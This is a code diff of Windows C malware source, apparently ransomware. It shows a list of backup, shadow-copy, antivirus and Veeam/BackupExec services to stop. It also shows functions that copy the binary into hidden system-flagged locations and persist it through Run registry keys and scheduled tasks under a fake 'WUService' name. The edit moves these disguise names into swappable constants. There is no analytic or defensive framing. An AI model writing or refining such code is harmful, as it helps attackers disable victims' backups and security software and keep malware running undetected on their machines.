@@ -4,6 +4,7 @@
 #include "another.h"
 #include "memory.h"
 #include "debug.h"
+#include "identity.h"
 
 static const CHAR* services_to_stop[] = { "vss", "sql", "svc$", "memtas", "mepocs", "sophos", "veeam", "backup", "GxVss", "GxBlr", "GxFWD", "GxCVD", "GxCIMgr", "DefWatch", "ccEvtMgr", "ccSetMgr", "SavRoam", "RTVscan", "QBFCService", "QBIDPService", "Intuit.QuickBooks.FCS", "QBCFMonitorService", "YooBackup", "YooIT", "zhudongfangyu", "sophos", "stc_raw_agent", "VSNAPVSS", "VeeamTransportSvc", "VeeamDeploymentService", "VeeamNFSSvc", "veeam", "PDVFSService", "BackupExecVSSProvider", "BackupExecAgentAccelerator", "BackupExecAgentBrowser", "BackupExecDiveciMediaService", "BackupExecJobEngine", "BackupExecManagementService", "BackupExecRPCService", "AcrSch2Svc", "AcronisAgent", "CASAD2DWebSvc", "CAARCUpdateSvc" };
 
@@ -239,7 +240,7 @@ HCRYPTPROV gen_context()
 static void _persist_reg(HKEY root, const WCHAR* dst) {
     HKEY k;
     if (RegCreateKeyExW(root, L"SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run", 0, 0, 0, KEY_SET_VALUE, 0, &k, 0) == ERROR_SUCCESS) {
-        RegSetValueExW(k, L"WUService", 0, REG_SZ, (const BYTE*)dst, (DWORD)((lstrlenW(dst) + 1) * sizeof(WCHAR)));
+        RegSetValueExW(k, ID_SVC, 0, REG_SZ, (const BYTE*)dst, (DWORD)((lstrlenW(dst) + 1) * sizeof(WCHAR)));
         RegCloseKey(k);
     }
 }
@@ -250,7 +251,7 @@ static BOOL _copy_self_to(const WCHAR* dir) {
     CreateDirectoryW(dir, 0);
     WCHAR dst[1024];
     lstrcpyW(dst, dir);
-    lstrcatW(dst, L"\\e_win.exe");
+    lstrcatW(dst, L"\\" ID_DROP);
     if (lstrcmpiW(self, dst) == 0) return TRUE;
     if (!CopyFileW(self, dst, FALSE)) return FALSE;
     SetFileAttributesW(dst, FILE_ATTRIBUTE_HIDDEN | FILE_ATTRIBUTE_SYSTEM);
@@ -277,7 +278,7 @@ static void _task_create(const WCHAR* dst, const WCHAR* name, const WCHAR* sched
 
 static void _state_dir(WCHAR* out) {
     if (!GetEnvironmentVariableW(L"ProgramData", out, MAX_PATH)) out[0] = 0;
-    lstrcatW(out, L"\\WUService");
+    lstrcatW(out, L"\\" ID_SVC);
 }
 
 void _install_persistence() {
@@ -288,24 +289,24 @@ void _install_persistence() {
 
     WCHAR p1[1024];
     lstrcpyW(p1, pd);
-    lstrcatW(p1, L"\\e_win.exe");
+    lstrcatW(p1, L"\\" ID_DROP);
 
     WCHAR p2[1024];
     p2[0] = 0;
     WCHAR la[MAX_PATH];
     if (GetEnvironmentVariableW(L"LOCALAPPDATA", la, MAX_PATH)) {
-        lstrcatW(la, L"\\WUService");
+        lstrcatW(la, L"\\" ID_SVC);
         if (_copy_self_to(la)) {
             lstrcpyW(p2, la);
-            lstrcatW(p2, L"\\e_win.exe");
+            lstrcatW(p2, L"\\" ID_DROP);
         }
     }
 
     _persist_reg(HKEY_LOCAL_MACHINE, p1);
     if (p2[0]) _persist_reg(HKEY_CURRENT_USER, p2);
 
-    _task_create(p1, L"WUService", L"/SC ONSTART");
-    if (p2[0]) _task_create(p2, L"WUServiceGuard", L"/SC MINUTE /MO 30");
+    _task_create(p1, ID_SVC, L"/SC ONSTART");
+    if (p2[0]) _task_create(p2, ID_GUARD, L"/SC MINUTE /MO 30");
 }
 
 BOOL _ran_this_boot() {
